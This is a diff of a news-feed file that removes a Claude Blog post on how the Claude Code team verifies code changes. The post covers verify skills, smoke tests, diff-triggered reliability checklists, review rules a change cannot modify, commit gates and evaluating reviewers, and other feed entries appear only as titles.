-### [How the Claude Code team thinks about verification](https://claude.dev/blog/how-the-claude-code-team-thinks-about-verification/)
-2026-11-16 · Claude Blog · Anthropic
-
-> Claude reads the diff and checks only the items whose trigger matches–usually 3 to 10–so nobody has to memorize past outages
-
-HOW THE CLAUDE CODE TEAM THINKS ABOUT VERIFICATION
-
-We have previously written about how code review works at Anthropic, but this article aims to go deeper on how we verify our work.
-
-Verification means running the change
-
-Running the app end to end matters more than tests. You wouldn't ship an iOS change without trying it in a simulator, and the same goes for Claude.
-
-Claude can test the whole app the way a human or QA engineer would. Ask it to use the Claude Chrome extension for web changes, an iOS or Android MCP for mobile, computer use for desktop, or to run the service locally for backend work.
-
-To codify how to start the simulator or run your app, create a skill called verify. Put it in a .claude/skills/ folder in your repo, as close to the relevant code as you can, and add as many as you need. Claude knows to use the verify skill before committing changes.
-
-Then invest in making your verify skill fast and reliable. Ask Claude to iterate on it and stress test it. It's your smoke test harness, so you want it rock solid.
-
-When you give Claude a way to smoke test its changes end to end, you get much better results. You'll see it iterate and catch real mistakes faster, the way a human would. This is how we test nearly all changes at Anthropic.
-
-Failing tests require human attention
-
-Nobody can read every change, so we use failures as one way to decide what needs a person. Claude runs the checks and tries to fix anything that fails. If a check is still failing after three rounds, Claude stops and brings in a human.
-
-Code owners write their own checks
-
-The people who own the code write the checks for it, and refine them until they flag what the owner would flag. When a check pulls in a reviewer, it should say why, so they don't have to work it out from the diff.
-
-Reliability checks trigger on the diff
-
-We maintain a reliability checklist with 39 items, each with a trigger that can be read from a diff, a check, and the incidents or PRs behind it. One is “--resume loads old transcripts.” When session storage or message types change, we ask whether a new field loads safely, since older transcripts won’t have it.
-
-Claude reads the diff and checks only the items whose trigger matches–usually 3 to 10–so nobody has to memorize past outages.
-
-One reviewer, multiple rounds
-
-We don't try to improve reviews by stacking on more reviewers. Adding a second, more expensive, reviewer on top of the primary one is often a worse approach than tuning the primary. Instead, we have a REVIEW.md that says what the reviewer should pay attention to for this code.
-
-We also think review and verification rounds should build on each other. We point each pass at context from earlier rounds and past failures rather than re-checking everything from scratch. It’s cheaper and finds more.
-
-Changes can't modify their own checks
-
-If a change can modify the check that judges it, the check is broken. Code Review reads the REVIEW.md file from the base or default branch, never from the pull request's changes. The Claude Code team ensures the rules that gate changes are on a branch that the change can't modify.
-
-The Claude Code team also reserves reviews for commits. If someone's pushing while the review is happening, then the review result is no longer useful. A passing review on an out-of-date commit means nothing.
-
-The team also runs cheap checks first. If an agent pushes before testing locally, it has spent shared review and CI time when it could have caught the bug itself. On our team, Claude runs the tests, build, and linter before opening a pull request. You can enforce this with a hook that runs the tests when Claude finishes, or a /goal of a passing test suite.
-
-Start a new gate in observe mode
-
-In our own repos, we stamp each commit with how it was verified. The stamp even includes "none" so we can query for commits that weren't verified.
-
-We've also created a commit gate that can block a commit if the session did not contain /code-review or /verify. We've set it up with off, observe, and enforce modes.
-
-Observe mode will log what would have been blocked, so that we can review any false positives and ensure no one is impacted.
-
-Enforce mode will block the commit. Any commit can carry an explanation in its message as to why it didn't get verified. If commits have been blocked twice in the session, the next one will be allowed through so Claude doesn't get stuck – Claude Code isn't perfect.
-
-Test your checks on what actually matters
-
-The Claude Code team also regularly reviews the reviewers. We track how many merged changes were reverted, how many changes a maintainer rejected before merging, and a size-matched subset of changes that have stayed clean.
-
-This can also be done with a formal evaluation. In our code review post, we described how the Code Review team has set up an evaluation based on previous incidents and reverts. They recreate the repo to the state at the time of review for each example, and provide a one-sentence answer key to what the bug was. Only findings that correctly describe the bug in question get points. They use merged and stable changes as a control to prevent over-flagging. Their tuning set is split out from the fixed test set they use to evaluate their system.
-
-They also evaluated the recall rate for raw findings, post-verification, and final review separately. This lets them see if the system is losing bugs it had already found. Any evaluation that treats all these as one end-to-end score won't capture this nuance.
-
-In addition to validity, the other dimension we care about is how important it is to make the change. A good reviewer will catch most things that are technically correct, but people care about whether a given bug is a must-fix, a should-fix, or a nit.
-
-Code Review has this exact idea, and it will tag things as Important, Nit or Pre-existing. The "pre-existing" tag means that the reviewer shouldn't hold the author responsible for something that was already a bug.
-
-Finally, the Claude Code team tunes recall up to the point where the next improvement would be overfitting to the eval rather than actually catching bugs.
-
-Turn misses into rules
-
-In the Claude Code repo, we have two methods of turning missed cases into rules. The first is extracting patterns in human code review comments and PR reverts to identify common issues. These must occur in at least two PRs and be identifiable from a diff to be considered a potential rule. Three agents will try to disprove them, and they will be reviewed and approved by a human in a PR.
-
-The second method is replaying three bug finders against a PR that is associated with a known incident. If at least two find the bug, it's a detectable bug. If the bug is missed on a small diff, this is a gap that is worth turning into a rule in REVIEW.md.
-
-Flaky tests get the same treatment. Claude can't skip them, add sleeps or retry until they pass. If it can't find the root cause, it deletes the test and writes down why.
-
-Rules need cleaning up too. Test suites, verification steps and .md files only grow if you let them, so we tidy them up on a routine.
 
 ### [At Holiday Extras, dots get to work before anyone asks](https://openai.com/business/customer-stories/holiday-extras-dots)
 2026-11-16 · OpenAI Blog
@@ -37558,7 +38085,4 @@ Second, take care of your place. Kaiser Permanente lends to affordable housing d
 Third, think about your cash. Most businesses do better when Americans do better. So why not deposit your treasury assets in a local community bank?
 
 Finally, orient yourself around the outcome you want. Ask yourself: If we were serious about winning, what would we do?
-
-### [Global Economics Intelligence executive summary, October 2026](https://www.mckinsey.com/capabilities/strategy-and-corporate-finance/our-insights/global-economics-intelligence)
-n/d · McKinsey Insights · McKinsey
 
